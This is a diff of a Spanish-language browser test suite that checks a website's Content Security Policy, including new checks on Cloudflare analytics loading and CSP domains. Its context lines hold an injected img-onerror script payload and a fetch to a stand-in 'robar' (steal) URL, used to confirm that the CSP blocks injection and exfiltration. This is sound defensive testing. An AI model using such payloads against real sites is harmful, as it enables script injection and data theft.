@@ -56,6 +56,9 @@ module.exports = async (BASE, FOTOS) => {
     const d = document.createElement('div'); d.innerHTML = '<img src="x" onerror="window.__inyectado = 2">'; document.body.appendChild(d); });
   await p.waitForTimeout(400);
   ok('La CSP bloquea scripts y eventos inyectados', await p.evaluate(() => window.__inyectado === 0));
+  ok('Las estadísticas de visitas no se cargan fuera del sitio publicado', await p.evaluate(() => !document.querySelector('script[src*="cloudflareinsights"]')));
+  ok('La CSP solo autoriza el dominio de estadísticas de Cloudflare', await p.evaluate(() => { const c = document.querySelector('meta[http-equiv="Content-Security-Policy"]').content;
+    return c.includes("connect-src 'self' https://cloudflareinsights.com;") && c.includes(' https://static.cloudflareinsights.com;'); }));
   const salida = await p.evaluate(async () => { try { await fetch('https://example.com/robar?d=1'); return 'enviado'; } catch (e) { return 'bloqueado'; } });
   ok('La CSP bloquea enviar datos a otros servidores', salida === 'bloqueado');
 
